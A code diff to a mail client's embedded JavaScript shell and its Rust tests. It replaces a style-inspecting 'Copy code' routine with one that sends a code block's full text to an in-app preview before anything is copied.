@@ -67,9 +67,10 @@ addL.call(d,'keydown',kd,true);addL.call(d,'wheel',wh,{passive:false,capture:tru
  var at=window.__bb&&window.__bb.menuAttach;if(at)at(d);
  readerTools(d,f)}}catch(e){}}
  function readerTools(d,f){
- // Mail cannot run its own script. Only these app-created buttons can post clipboard text.
+ // Mail cannot run its own script. Only the shell's own Copy code buttons post code text (for the app's preview).
  var style=mkEl.call(d,'style');
  style.textContent='::highlight(mdmail-search){background:#f3cb82;color:#20160d}';
+ ownSheets.add(style);
  addC.call(gDE.call(d),style);
  var terms=f._terms;
  if(terms.length)try{
@@ -129,212 +130,29 @@ m(true);try{new ResizeObserver(function(){m(false);if(cbox&&cur===f)requestAnima
 try{addL.call(gView.call(f.contentDocument),'resize',function(){if(!conv)requestAnimationFrame(function(){m(false)})})}catch(e){}}
 // "Copy code" over each <pre><code> of the page on screen (at most 80). The buttons are drawn in
 // the shell's own document, above the frame, so no style of the message reaches them: a message
-// cannot hide one, stretch it over the page or move it off its block. Only a block that shows
-// gets one, and a click copies only the text that shows in it (`seenText`: no display:none,
-// transparent, tiny or moved-away runs). At the click the button is checked again: as drawn, a
-// small box inside its block, or nothing is copied.
-var cbox=null,gFC=Object.getOwnPropertyDescriptor(Node.prototype,'firstChild').get,gNS=Object.getOwnPropertyDescriptor(Node.prototype,'nextSibling').get,
-gNV=Object.getOwnPropertyDescriptor(Node.prototype,'nodeValue').get,gConn=Object.getOwnPropertyDescriptor(Node.prototype,'isConnected').get,
-gSL=Object.getOwnPropertyDescriptor(EP,'scrollLeft').get,qs1=EP.querySelector,CODE_MAX=131072;
-function alpha(c){var m=/rgba?\(([^)]*)\)/.exec(c||'');if(!m)return c==='transparent'?0:1;var p=m[1].split(/[,\/]/);return p.length>3?parseFloat(p[3]):1}
-// a colour as [r,g,b] (a computed rgb()/rgba(), or #rrggbb); null when it is not one
-function rgb3(c){var m=/rgba?\(([^)]*)\)/.exec(c||'');if(m){var p=m[1].split(/[\s,\/]+/).filter(function(x){return x!==''});return p.length>=3?[+p[0],+p[1],+p[2]]:null}
-m=/^#([0-9a-f]{2})([0-9a-f]{2})([0-9a-f]{2})/i.exec(c||'');return m?[parseInt(m[1],16),parseInt(m[2],16),parseInt(m[3],16)]:null}
-function lum(c){var v=c.map(function(x){x/=255;return x<=0.03928?x/12.92:Math.pow((x+0.055)/1.055,2.4)});return 0.2126*v[0]+0.7152*v[1]+0.0722*v[2]}
-// what an element's text is painted on: the nearest solid background up the tree, the page's at the
-// root; null over a picture or a gradient (what shows can't be told: taken as not shown)
-function under(el){for(var e=el;e&&gNT.call(e)===1;e=gPE.call(e)){var cs=gCS(e);if(cs.backgroundImage&&cs.backgroundImage!=='none')return null;if(alpha(cs.backgroundColor)>=0.5)return rgb3(cs.backgroundColor)}return rgb3((cur&&cur._bg)||'#ffffff')}
-// text in about the colour of what it is on (under 1.5:1), or on a picture or a gradient, does not show
-function faint(cs,el){var fg=rgb3(cs.webkitTextFillColor||cs.color),bg=under(el);if(!fg)return false;if(!bg)return true;var a=lum(fg),b=lum(bg);return (Math.max(a,b)+0.05)/(Math.min(a,b)+0.05)<1.5}
-// a transform that shrinks, mirrors or turns what it draws (a plain move is no harm)
-function squashed(cs){var t=cs.transform;if(t&&t!=='none'){var m=/^matrix\(([^)]*)\)/.exec(t);if(!m)return true;var v=m[1].split(',').map(parseFloat);
-if(Math.hypot(v[0],v[1])<0.5||Math.hypot(v[2],v[3])<0.5||v[0]<=0||v[3]<=0)return true}
-if(cs.scale&&cs.scale!=='none'&&cs.scale.split(/\s+/).some(function(x){return parseFloat(x)<0.5}))return true;if(cs.rotate&&cs.rotate!=='none'&&parseFloat(cs.rotate)!==0)return true;
-return !!cs.zoom&&parseFloat(cs.zoom)<0.5}
-// drawn through a filter or a mask (either can make it see-through or blank)
-function veiled(cs){var mk=cs.maskImage||cs.webkitMaskImage;return !!(cs.filter&&cs.filter!=='none'||mk&&mk!=='none'||cs.mixBlendMode&&cs.mixBlendMode!=='normal')}
-// an element the reader cannot see: not laid out, hidden, faint, coloured like what it is on, tiny,
-// filtered, masked, squashed, clipped away or moved off its block
-function unseen(el,box){var cs=gCS(el);if(cs.display==='none'||cs.visibility!=='visible'||parseFloat(cs.opacity)<0.5||parseFloat(cs.fontSize)<6||alpha(cs.color)<0.5||alpha(cs.webkitTextFillColor||cs.color)<0.5)return true;
-if(cs.clipPath&&cs.clipPath!=='none'||cs.clip&&cs.clip!=='auto')return true;
-if(veiled(cs)||squashed(cs))return true;
-var r=gBCR.call(el);if(cs.overflow!=='visible'&&(r.width<1||r.height<1))return true;
-if(faint(cs,el))return true;
-return !!box&&r.width>0&&r.height>0&&(r.right<=box[0]||r.left>=box[2]||r.bottom<=box[1]||r.top>=box[3])}
-// the block itself shows: every element up to the page's root is visible, not faded out (the
-// product of their opacities), not filtered, masked or squashed
-function blockShows(pre){try{if(!gConn.call(pre))return false;var op=1;for(var e=pre;e&&gNT.call(e)===1;e=gPE.call(e)){var cs=gCS(e);if(cs.display==='none'||cs.visibility!=='visible')return false;op*=parseFloat(cs.opacity);if(op<0.5)return false;
-if(veiled(cs)||squashed(cs))return false}
-var cs2=gCS(pre);return alpha(cs2.color)>=0.5&&parseFloat(cs2.fontSize)>=6&&!faint(cs2,pre)}catch(e){return false}}
-var mkR=DP.createRange,rSel=Range.prototype.selectNodeContents,rRects=Range.prototype.getClientRects,rStart=Range.prototype.setStart,rEnd=Range.prototype.setEnd,
-efps=DP.elementsFromPoint,nCont=Node.prototype.contains,mtch=EP.matches,gSheets=dget('styleSheets'),gFonts=dget('fonts'),ffEach=FontFaceSet.prototype.forEach,
-gOD=Object.getOwnPropertyDescriptor(Node.prototype,'ownerDocument').get,sTC=Object.getOwnPropertyDescriptor(Node.prototype,'textContent').set,qsaE=EP.querySelectorAll,
-codeOff=0,codeWhy='',codeTrick='',sheeted=new WeakSet(),CODE_ELS=4000,CODE_PTS=20000,PAGE_ELS=20000;
-// the shell's own rule in the page: code reads left to right, in a right-to-left mail too (a
-// message that still turns something in a block right to left is refused, `tricky`)
-function codeSheet(d){try{if(sheeted.has(d))return;sheeted.add(d);var s=mkEl.call(d,'style');sTC.call(s,'pre,pre code{direction:ltr!important;unicode-bidi:isolate!important}');addC.call(gDE.call(d),s)}catch(e){}}
-// what of `pre`'s content the reader can reach: its whole scrolled area, cut by itself and by every
-// box around it that clips without scrolling
-function reach(pre){var p=gBCR.call(pre),L=p.left-gSL.call(pre),T=p.top-gST.call(pre),b=[L,T,L+Math.max(gSW.call(pre),p.width),T+Math.max(gSH.call(pre),p.height)];
-for(var e=pre;e&&gNT.call(e)===1;e=gPE.call(e)){var tn=gTN.call(e);if(tn==='BODY'||tn==='HTML')break;var cs=gCS(e),r=gBCR.call(e);
-if(/hidden|clip/.test(cs.overflowX)){b[0]=Math.max(b[0],r.left);b[2]=Math.min(b[2],r.right)}if(/hidden|clip/.test(cs.overflowY)){b[1]=Math.max(b[1],r.top);b[3]=Math.min(b[3],r.bottom)}}return b}
-// the page's style rules as the browser read them (CSSOM: escapes undone), through @import,
-// @media, @supports, @layer, @container and nesting: each rule's selector and whether it only
-// sets what cannot change the text (outline, cursor, transitions, underline), and the families
-// of its @font-face rules. null when a sheet can't be read (then nothing is copied).
-function harmless(st){if(!st||!st.length)return true;for(var i=0;i<st.length;i++)if(!/^(outline|cursor|transition|text-decoration|caret-color|-webkit-tap-highlight-color)/.test(st[i]))return false;return true}
-function walkRules(rs,out,depth){if(depth>8)return false;for(var i=0;i<rs.length;i++){var r=rs[i];
-if(typeof r.selectorText==='string')out.sel.push([r.selectorText,harmless(r.style)]);
-if(r.type===3){if(r.styleSheet&&!walkSheet(r.styleSheet,out,depth+1))return false;continue}
-if(r.type===5){var f=r.style&&r.style.getPropertyValue('font-family');if(f)out.fonts.push(f)}
-if(r.cssRules&&r.cssRules.length&&!walkRules(r.cssRules,out,depth+1))return false}return true}
-function walkSheet(sh,out,depth){var rs;try{rs=sh.cssRules}catch(e){return false}return !!rs&&walkRules(rs,out,depth)}
-function pageRules(d){var out={sel:[],fonts:[]};try{var ss=gSheets.call(d);for(var i=0;i<ss.length;i++)if(!walkSheet(ss[i],out,0))return null}catch(e){return null}return out}
-function famList(s){return String(s||'').split(',').map(function(x){return x.trim().replace(/^["']|["']$/g,'').toLowerCase()}).filter(function(x){return x!==''})}
-// the block is laid out or styled so what shows may differ from the text in it, or shows something
-// that is not its text: the reason ('' none); then nothing is copied. An allow-list (`allowStyle`)
-// rather than a list of tricks: the pre and everything in it, every page element whose box (with
-// its outline and shadows) reaches over the pre, and the pre's ancestors (for what can still
-// paint over, fade or cut their content) must each use only plain, known-safe values. Before that:
-// a style sheet that can't be read, ::first-line / ::first-letter anywhere, text in the pre outside
-// the code, a nested code or pre, a font the page brings (@font-face can draw any glyph as
-// another), a :hover / :active / :focus rule matching anything of the block, and blocks or pages
-// past what is checked.
-var REPLACED=/^(IMG|IMAGE|INPUT|TEXTAREA|SELECT|OPTION|BUTTON|CANVAS|SVG|MATH|OBJECT|EMBED|VIDEO|AUDIO|IFRAME|FRAME|PICTURE|METER|PROGRESS|MARQUEE|NOSCRIPT|TEMPLATE|SLOT|PRE|CODE)$/;
-function px(v){var n=parseFloat(v);return isNaN(n)?0:n}
-// how far a box's paint reaches past its border box: its outline, box shadows and text shadows
-function overhang(cs){var o=0;if(cs.outlineStyle&&cs.outlineStyle!=='none')o=Math.max(o,px(cs.outlineWidth)+Math.abs(px(cs.outlineOffset)));
-[cs.boxShadow,cs.textShadow].forEach(function(s){if(s&&s!=='none'){var nums=(s.replace(/rgba?\([^)]*\)/g,'').match(/-?[\d.]+px/g)||[]);var t=0;for(var i=0;i<nums.length;i++)t+=Math.abs(parseFloat(nums[i]));o=Math.max(o,t)}});return o}
-function contrast(a,b){var x=lum(a),y=lum(b);return (Math.max(x,y)+0.05)/(Math.min(x,y)+0.05)}
-// an element's own direct text (not its children's)
-function ownText(e){for(var n=gFC.call(e);n;n=gNS.call(n))if(gNT.call(n)===3&&/\S/.test(gNV.call(n)))return true;return false}
-function pseudoOk(e,loose){for(var q=0;q<3;q++){var ps=gCS(e,['::before','::after','::marker'][q]),c=ps.content;if(!c||c==='none'||c==='normal')continue;
-if(q===2&&!/list-item/.test(gCS(e).display))continue;
-// an ancestor's empty, in-flow pseudo-box (a clearfix) paints nothing over the block
-if(loose&&(c==='""'||c==="''")&&ps.position==='static'&&alpha(ps.backgroundColor)<0.01&&(!ps.backgroundImage||ps.backgroundImage==='none')&&px(ps.borderTopWidth)+px(ps.borderBottomWidth)+px(ps.borderLeftWidth)+px(ps.borderRightWidth)===0)continue;
-return false}return true}
-// `role`: 'pre', 'chain' (the code and every box between it and the pre), 'in' (inside the code,
-// or in the pre beside the code), 'over' (a page element reaching over the pre), 'up' (an
-// ancestor of the pre). `size`: the code's font size.
-function allowStyle(e,role,size){var cs=gCS(e),tn=String(gTN.call(e)).toUpperCase(),fs=px(cs.fontSize);
-if(role==='up'){
-if(cs.visibility!=='visible')return 'visibility';if(veiled(cs)||cs.backdropFilter&&cs.backdropFilter!=='none'||cs.clipPath&&cs.clipPath!=='none')return 'veiled';if(squashed(cs))return 'transform';
-if(cs.outlineStyle!=='none'&&px(cs.outlineWidth)>0&&px(cs.outlineOffset)<0)return 'outline';
-if(!/^(none|underline)$/.test(cs.textDecorationLine||'none'))return 'decoration';
-if(!pseudoOk(e,true))return 'content';return ''}
-if(role==='over'){
-// over the block: it may paint nothing at all
-if(REPLACED.test(tn)&&tn!=='PRE'&&tn!=='CODE')return 'over-replaced';if(ownText(e))return 'over-text';if(paints(e))return 'over-paint';
-if(px(cs.borderTopWidth)+px(cs.borderBottomWidth)+px(cs.borderLeftWidth)+px(cs.borderRightWidth)>0&&cs.borderStyle!=='none')return 'over-border';
-if(overhang(cs)>0)return 'over-shadow';if(veiled(cs)||cs.backdropFilter&&cs.backdropFilter!=='none')return 'over-veiled';if(!pseudoOk(e,false))return 'over-content';return ''}
-if(tn==='BR'||tn==='WBR')return '';
-if(REPLACED.test(tn)&&!(role==='pre'&&tn==='PRE')&&!(role==='chain'&&tn==='CODE'&&e===arguments[3]))return 'replaced';
-// layout: where the text is, and in which order
-if(role==='pre'){if(!(cs.position==='static'||cs.position==='relative'&&[cs.top,cs.left,cs.right,cs.bottom].every(function(v){return v==='auto'||px(v)===0})))return 'position';if(!/^(block|flow-root)$/.test(cs.display))return 'display'}
-else{if(cs.position!=='static')return 'position';
-var ok=role==='chain'?/^(inline|block)$/.test(cs.display):cs.display==='inline'||cs.display==='inline-block'&&ownText(e)&&cs.overflow==='visible';if(!ok)return 'display'}
-if(cs.float!=='none')return 'float';if(cs.order&&cs.order!=='0')return 'order';
-if([cs.marginTop,cs.marginRight,cs.marginBottom,cs.marginLeft].some(function(v){return px(v)<0}))return 'margin';
-if(px(cs.textIndent)!==0)return 'indent';
-if(cs.writingMode&&cs.writingMode!=='horizontal-tb'||cs.direction!=='ltr'||!/^(normal|isolate)$/.test(cs.unicodeBidi||'normal'))return 'bidi';
-var va=cs.verticalAlign;if(!/^(baseline|sub|super|top|middle|bottom|text-top|text-bottom)$/.test(va)&&Math.abs(px(va))>0.5*fs)return 'vertical-align';
-if(cs.lineHeight!=='normal'&&px(cs.lineHeight)<0.8*fs)return 'line-height';
-if(px(cs.tabSize)>8)return 'tab-size';
-// paint: nothing over, through or instead of the glyphs
-if(cs.visibility!=='visible'||cs.contentVisibility&&cs.contentVisibility!=='visible')return 'visibility';
-if(parseFloat(cs.opacity)<0.99)return 'opacity';
-if(cs.transform&&cs.transform!=='none'||cs.scale&&cs.scale!=='none'||cs.rotate&&cs.rotate!=='none'||cs.translate&&cs.translate!=='none'||cs.zoom&&cs.zoom!=='normal'&&parseFloat(cs.zoom)!==1)return 'transform';
-if(veiled(cs)||cs.backdropFilter&&cs.backdropFilter!=='none'||cs.clipPath&&cs.clipPath!=='none')return 'veiled';
-if(cs.outlineStyle!=='none'&&px(cs.outlineWidth)>0)return 'outline';
-if(cs.boxShadow&&cs.boxShadow!=='none'||cs.textShadow&&cs.textShadow!=='none')return 'shadow';
-var dl=cs.textDecorationLine||'none';if(!/^(none|underline)$/.test(dl))return 'decoration';
-if(dl==='underline'){var th=cs.textDecorationThickness;if(th&&!/^(auto|from-font)$/.test(th)&&px(th)>0.15*fs)return 'decoration';var uo=cs.textUnderlineOffset;if(uo&&uo!=='auto'&&Math.abs(px(uo))>0.3*fs)return 'decoration'}
-if(cs.letterSpacing!=='normal'&&Math.abs(px(cs.letterSpacing))>0.05*fs)return 'spacing';if(cs.wordSpacing!=='normal'&&Math.abs(px(cs.wordSpacing))>0.2*fs)return 'spacing';
-if(cs.textTransform&&cs.textTransform!=='none')return 'letters';
-if(px(cs.webkitTextStrokeWidth)>0||cs.webkitTextSecurity&&cs.webkitTextSecurity!=='none')return 'letters';
-if(fs<8)return 'size';if(role!=='pre'&&Math.abs(fs-size)>0.5)return 'size';
-var fg=rgb3(cs.color),fill=cs.webkitTextFillColor||cs.color;if(alpha(cs.color)<0.99||alpha(fill)<0.99)return 'color';
-var bg=under(e);if(!bg)return 'background';if(!fg||contrast(rgb3(fill)||fg,bg)<2)return 'contrast';
-if(!/^(auto|default|text|pointer)$/.test(cs.cursor))return 'cursor';
-if(!pseudoOk(e,false))return 'content';
-if(role!=='pre'&&/^(normal|nowrap)$/.test(cs.whiteSpace||'')){for(var n2=gFC.call(e);n2;n2=gNS.call(n2))if(gNT.call(n2)===3&&/\n/.test(gNV.call(n2)))return 'breaks'}
-return ''}
-function tricky(pre,code,d){try{
-var R=pageRules(d);if(!R)return 'sheets';
-for(var i=0;i<R.sel.length;i++)if(/::?first-(line|letter)/i.test(R.sel[i][0]))return 'first-line';
-var outside=false;(function walkOut(el){for(var n=gFC.call(el);n&&!outside;n=gNS.call(n)){if(n===code)continue;var t=gNT.call(n);if(t===3){if(/\S/.test(gNV.call(n)))outside=true}else if(t===1)walkOut(n)}})(pre);
-if(outside)return 'outside';
-if(qsaE.call(code,'code,pre').length)return 'nested';
-var all=qsaE.call(pre,'*');if(all.length>=CODE_ELS)return 'size';
-var size=px(gCS(code).fontSize),p=gBCR.call(pre),block=[pre],ups=[],overs=[];
-for(var a=0;a<all.length;a++)block.push(all[a]);
-for(var u=gPE.call(pre);u&&gNT.call(u)===1;u=gPE.call(u))ups.push(u);
-// page elements reaching over the pre: their box with its outline and shadows
-var page=qsa.call(d,'*');if(page.length>PAGE_ELS)return 'size';
-for(var g=0;g<page.length;g++){var e=page[g];if(nCont.call(e,pre)||nCont.call(pre,e))continue;var cs=gCS(e);if(cs.display==='none')continue;
-var r=gBCR.call(e),o=overhang(cs);
-// a pseudo-box placed out of flow can reach anywhere: it counts as over the pre
-var loose=false;for(var q=0;q<2;q++){var ps=gCS(e,q?'::after':'::before');if(ps.content&&ps.content!=='none'&&ps.content!=='normal'&&/absolute|fixed/.test(ps.position))loose=true}
-if(loose||r.right+o>p.left&&r.left-o<p.right&&r.bottom+o>p.top&&r.top-o<p.bottom)overs.push(e)}
-var fams={};R.fonts.forEach(function(f){famList(f).forEach(function(x){fams[x]=1})});
-ffEach.call(gFonts.call(d),function(f){famList(f.family).forEach(function(x){fams[x]=1})});
-for(var k=0;k<block.length;k++)if(famList(gCS(block[k]).fontFamily).some(function(x){return fams[x]}))return 'font';
-// :hover / :active / :focus rules: the reader looked with the pointer on the block, at the click it
-// is on the button; any such rule matching anything of the block (or over it, or around it) refuses
-var dyn=[];for(var i2=0;i2<R.sel.length;i2++){var s=R.sel[i2][0];if(/:(hover|active|focus)/i.test(s)){var st=s.replace(/:(hover|active|focus-within|focus-visible|focus)(?![\w-])/gi,'').trim();dyn.push(st===''?'*':st)}}
-var every=block.concat(ups,overs);
-for(var k2=0;k2<every.length;k2++)for(var j=0;j<dyn.length;j++){var hit;try{hit=mtch.call(every[k2],dyn[j])}catch(x){return 'hover'}if(hit)return 'hover'}
-var chain=[];for(var c=code;c&&c!==pre;c=gPE.call(c))chain.push(c);
-for(var b=0;b<block.length;b++){var el=block[b],role=el===pre?'pre':chain.indexOf(el)>=0?'chain':'in',why=allowStyle(el,role,size,code);if(why)return 'style:'+why}
-for(var v=0;v<overs.length;v++){var w2=allowStyle(overs[v],'over',size);if(w2)return 'style:'+w2}
-// the opacities on the way down to the pre, together
-var op=1;for(var z=0;z<ups.length;z++){op*=parseFloat(gCS(ups[z]).opacity);var w3=allowStyle(ups[z],'up',size);if(w3)return 'style:'+w3}if(op<0.99)return 'style:opacity';
-return ''}catch(x){return 'error'}}
-// an element that hides what is under it: shown, not faded out, with a solid background or a
-// picture (a transparent box over text hides nothing)
-function paints(e){var cs=gCS(e);if(cs.display==='none'||cs.visibility!=='visible')return false;var op=1;for(var a=e;a&&gNT.call(a)===1;a=gPE.call(a)){op*=parseFloat(gCS(a).opacity);if(op<0.5)return false}
-var tn=String(gTN.call(e)).toUpperCase();return alpha(cs.backgroundColor)>=0.5||!!cs.backgroundImage&&cs.backgroundImage!=='none'||/^(IMG|SVG|VIDEO|CANVAS|IFRAME|OBJECT|EMBED)$/.test(tn)}
-// boxes that paint over the page without taking the pointer (pointer-events:none, positioned):
-// the hit test below does not find them. null: the page is too big to look through (refused).
-function ghosts(d,code){var v=[],all=qsa.call(d,'*');if(all.length>PAGE_ELS)return null;for(var i=0;i<all.length;i++){var e=all[i];if(nCont.call(e,code))continue;var cs=gCS(e);
-if(cs.pointerEvents!=='none'||cs.position==='static'||!paints(e))continue;var r=gBCR.call(e);if(r.width>0&&r.height>0)v.push([e,r])}return v}
-// whether the point (x, y) of text node `n` (in `par`) is under something else that paints: the
-// first box at the point that holds the text is its own; anything above it that paints covers it
-// (a child of the same parent too, static or not)
-function hidden(n,par,x,y,d,gh){var st=efps.call(d,x,y);for(var k=0;k<st.length;k++){var h=st[k];if(nCont.call(h,n))break;if(paints(h))return true}
-for(var j=0;j<gh.length;j++){var q=gh[j][1];if(!nCont.call(gh[j][0],n)&&x>=q.left&&x<q.right&&y>=q.top&&y<q.bottom)return true}return false}
-// where text node `n` (in `par`) is, tried character by character (each glyph's own box): 0 on
-// screen, 1 reachable but scrolled off screen, 2 out of reach or any character covered by another
-// element (left out), 3 cut by its box (part of it shows, part can never), 4 too much to try
-// (`budget` of characters spent: refused)
-function place(n,par,box,scr,d,gh,budget){var v=gNV.call(n),rg=mkR.call(d),off=false,inside=0,away=0;
-for(var i=0;i<v.length;i++){var c=v.charCodeAt(i);if(c>=0xDC00&&c<=0xDFFF||/\s/.test(v.charAt(i)))continue;
-if(--budget.n<0)return 4;var j=i+1;if(c>=0xD800&&c<=0xDBFF&&j<v.length)j++;
-rStart.call(rg,n,i);rEnd.call(rg,n,j);var rs=rRects.call(rg),seen=false;
-for(var q=0;q<rs.length;q++){var r=rs[q];if(r.width<=0||r.height<=0)continue;seen=true;
-if(r.right<=box[0]||r.left>=box[2]||r.bottom<=box[1]||r.top>=box[3]){away++;continue}
-if(r.left<box[0]-1||r.right>box[2]+1||r.top<box[1]-1||r.bottom>box[3]+1)return 3;
-inside++;var x=(r.left+r.right)/2,y=(r.top+r.bottom)/2;if(x<scr[0]||x>=scr[2]||y<scr[1]||y>=scr[3]){off=true;continue}
-if(hidden(n,par,x,y,d,gh))return 2}
-if(!seen)away++}
-if(away&&inside)return 3;if(away||!inside)return 2;return off?1:0}
-// the text of `code` that shows inside its block (`pre`, what of it can be reached): no hidden,
-// faint, background-coloured, covered, faded (the product of the opacities on the way) or
-// moved-away runs. `codeOff`: how much of it is scrolled off screen now; `codeWhy`: why nothing is
-// copied ("cut": text its box cuts off, so only a part of it can ever be seen; "layout": the block
-// is laid out or styled so what shows may not be its text, `tricky`; "size": too big to check)
-function seenText(pre,code){codeOff=0;codeWhy='';codeTrick='';try{var d=gOD.call(pre),box=reach(pre),out=[],len=0;
-if(!blockShows(pre))return '';codeTrick=tricky(pre,code,d);if(codeTrick==='size'){codeWhy='size';return ''}if(codeTrick){codeWhy='layout';return ''}
-var op=1;for(var e=code;e&&e!==pre;e=gPE.call(e)){if(unseen(e,box))return '';op*=parseFloat(gCS(e).opacity)}if(op<0.5)return '';
-var gh=ghosts(d,code);if(!gh){codeWhy='size';return ''}
-var p=gBCR.call(pre),fr=cur?gBCR.call(cur):{left:0,top:0},w=gView.call(d),budget={n:CODE_PTS},
-scr=[Math.max(0,-fr.left,p.left),Math.max(0,-fr.top,p.top),Math.min(w.innerWidth,innerWidth-fr.left,p.right),Math.min(w.innerHeight,innerHeight-fr.top,p.bottom)];
-(function walk(el,o){for(var n=gFC.call(el);n&&len<=CODE_MAX&&codeWhy!=='size';n=gNS.call(n)){var t=gNT.call(n);if(t===3){var v=gNV.call(n);
-if(/\S/.test(v)){var at=place(n,el,box,scr,d,gh,budget);if(at===4){codeWhy='size';return}if(at===2)continue;if(at===3){codeWhy='cut';continue}if(at===1)codeOff+=v.length}out.push(v);len+=v.length}
-else if(t===1){var tn=gTN.call(n);if(tn==='BR'){out.push('\n');len++;continue}if(tn==='STYLE'||tn==='SCRIPT'||tn==='TEMPLATE'||tn==='NOSCRIPT')continue;
-var o2=o*parseFloat(gCS(n).opacity);if(o2>=0.5&&!unseen(n,box))walk(n,o2)}}})(code,op);
-if(codeWhy)return '';
-return len>CODE_MAX?'':out.join('')}catch(e){return ''}}
+// cannot hide one, stretch it over the page or move it off its block. At the click the button is
+// checked again (a trusted click, as drawn: a small box at the top right of its block), and the
+// code element's whole text is posted: its textContent (every text node, hidden or not, in
+// document order; a <br> as a line break), not what renders. Nothing is copied here: the app shows
+// that exact text in its own preview, with tabs, blank runs and invisible characters marked, and
+// only Copy there writes the clipboard (v32-copycode, "Preview, then Copy": no style of the
+// message is judged any more).
+var cbox=null,qs1=EP.querySelector,CODE_MAX=131072,sheeted=new WeakSet(),ownSheets=new WeakSet(),
+sTC=Object.getOwnPropertyDescriptor(Node.prototype,'textContent').set,gNV=Object.getOwnPropertyDescriptor(Node.prototype,'nodeValue').get,
+gConn=Object.getOwnPropertyDescriptor(Node.prototype,'isConnected').get,gOD=Object.getOwnPropertyDescriptor(Node.prototype,'ownerDocument').get,
+mkTW=DP.createTreeWalker,twNext=TreeWalker.prototype.nextNode;
+// the shell's own rule in the page: code reads left to right, in a right-to-left mail too
+function codeSheet(d){try{if(sheeted.has(d))return;sheeted.add(d);var s=mkEl.call(d,'style');ownSheets.add(s);sTC.call(s,'pre,pre code{direction:ltr!important;unicode-bidi:isolate!important}');addC.call(gDE.call(d),s)}catch(e){}}
+// the code element's text as textContent has it (a <br> as a line break); null past CODE_MAX
+// Unicode scalar values (too long to post: refused, "size"). A surrogate pair counts once,
+// even when its two units straddle adjacent text nodes.
+function codeText(code){try{var w=mkTW.call(gOD.call(code),code,5),out=[],len=0,n,high=false;
+while((n=twNext.call(w))){var t=gNT.call(n);if(t===3){var v=gNV.call(n);out.push(v);
+for(var i=0;i<v.length;i++){var u=v.charCodeAt(i);if(!(high&&u>=0xdc00&&u<=0xdfff)&&++len>CODE_MAX)return null;high=u>=0xd800&&u<=0xdbff}
+}else if(t===1&&gTN.call(n)==='BR'){out.push('\n');high=false;if(++len>CODE_MAX)return null}}
+return out.join('')}catch(e){return null}}
+// the block has a box on screen to put a button on
+function blockShows(pre){try{if(!gConn.call(pre)||gCS(pre).visibility!=='visible')return false;var r=gBCR.call(pre);return r.width>0&&r.height>0}catch(e){return false}}
 function codeClear(){if(cbox){cbox.remove();cbox=null}}
 function codeStyle(dark){return 'all:initial;position:fixed;display:block;box-sizing:border-box;height:20px;padding:0 6px;margin:0;border-radius:4px;font:11px/18px system-ui,sans-serif;cursor:pointer;white-space:nowrap;opacity:1;visibility:visible;pointer-events:auto;'+
 (dark?'background:#2b2522;color:#f3ece6;border:1px solid rgba(255,255,255,.28)':'background:#ffffff;color:#20160d;border:1px solid rgba(0,0,0,.22)')}
@@ -346,8 +164,9 @@ cbox=document.createElement('div');cbox.style.cssText='all:initial;position:fixe
 // the wheel over a button scrolls the message under it (in a conversation the reader takes it: wh)
 cbox.addEventListener('wheel',function(e){if(conv)return;e.preventDefault();try{f.contentWindow.scrollBy(e.deltaX,e.deltaY)}catch(x){}},{passive:false});
 for(var j=0;j<list.length;j++)(function(pre,code){var b=document.createElement('button');b.type='button';b.textContent='Copy code';b.style.cssText=st;b._pre=pre;b._code=code;b._f=f;
+b.setAttribute('aria-label','Copy code: preview the text first');
 b.addEventListener('click',function(e){e.preventDefault();e.stopPropagation();if(!e.isTrusted||cur!==f||!cbox||b.parentNode!==cbox||!codeOk(b))return;
-var t=seenText(pre,code);if(codeWhy)post('code:'+JSON.stringify([f._s,'',0,codeWhy]));else if(t&&t.length<=CODE_MAX)post('code:'+JSON.stringify([f._s,t,codeOff]))});cbox.appendChild(b)})(list[j][0],list[j][1]);
+var t=codeText(code);if(t===null)post('code:'+JSON.stringify([f._s,'','size']));else post('code:'+JSON.stringify([f._s,t]))});cbox.appendChild(b)})(list[j][0],list[j][1]);
 document.body.appendChild(cbox);codePlace()}
 // each button at the top right of its block while the block is on screen and wide enough (on a
 // block shorter than the button, it hangs from the block's top edge)
@@ -392,9 +211,9 @@ keep:function(){if(nxt)nxt._keep=1},
 cur:function(){return cur},
 cancel:function(s){seq=s;if(nxt){nxt.remove();nxt=null}},
 dim:function(on){if(cur)cur.style.opacity=on?'0.4':'';if(cbox)cbox.style.visibility=on?'hidden':''},
-// tests and probes: where each Copy code button is and what it would copy (nothing is posted)
+// tests and probes: where each Copy code button is and the text it would post (nothing is posted)
 codes:function(){var v=[];if(!cbox)return v;codePlace();for(var i=0;i<cbox.children.length;i++){var b=cbox.children[i],r=b.getBoundingClientRect();
-v.push({shown:gCS(b).display!=='none',ok:gCS(b).display!=='none'&&codeOk(b),x:r.left,y:r.top,w:r.width,h:r.height,text:seenText(b._pre,b._code),off:codeOff,why:codeWhy,trick:codeTrick})}return v},
+v.push({shown:gCS(b).display!=='none',ok:gCS(b).display!=='none'&&codeOk(b),x:r.left,y:r.top,w:r.width,h:r.height,text:codeText(b._code)})}return v},
 // the Files preview: Left / Right go back to the app (previous / next file), scroll keys sent from it
 arrows:function(on){arrows=!!on},
 scroll:function(k){if(!cur)return;try{var w=cur.contentWindow,h=Math.max(40,w.innerHeight-40);
@@ -712,7 +531,7 @@ fn sanitize_pass(s: &str, links_off: bool) -> Result<Option<String>, ()> {
 }
 
 #[cfg(test)]
-mod tests {
+pub(crate) mod tests {
     use super::{nav_decision, parse_key, sanitize_mail_html as san, Nav};
 
     /// Every saved prototype the shell calls (`name.call(`) is defined in it: a missing one is a
@@ -728,21 +547,22 @@ mod tests {
     }
 
     /// Copy code is the shell's own: no button is put into the message's document (its CSS could
-    /// restyle one), the copied text is what shows rather than `textContent`, and a click is
-    /// checked again before anything is posted.
+    /// restyle one), a click is checked again before anything is posted, and what is posted is the
+    /// code's whole text for the app's preview: the page writes no clipboard and judges no style.
     #[test]
     fn copy_code_buttons_live_outside_the_message() {
         let js = super::SHELL_JS;
-        assert!(!js.contains("mkEl.call(d,'button')") && !js.contains("textContent;if(text"), "no button inside the message");
+        assert!(!js.contains("mkEl.call(d,'button')"), "no button inside the message");
         assert!(js.contains("document.createElement('button')") && js.contains("document.body.appendChild(cbox)"));
         assert!(js.contains("if(!e.isTrusted||cur!==f||!cbox||b.parentNode!==cbox||!codeOk(b))return;"));
-        assert!(js.contains("var t=seenText(pre,code);"));
+        assert!(js.contains("var t=codeText(code);"));
+        for gone in ["seenText", "tricky", "refStyles", "elementsFromPoint", "efps", "pageRules", "contrast(", "navigator.clipboard", "execCommand"] { assert!(!js.contains(gone), "{gone}"); }
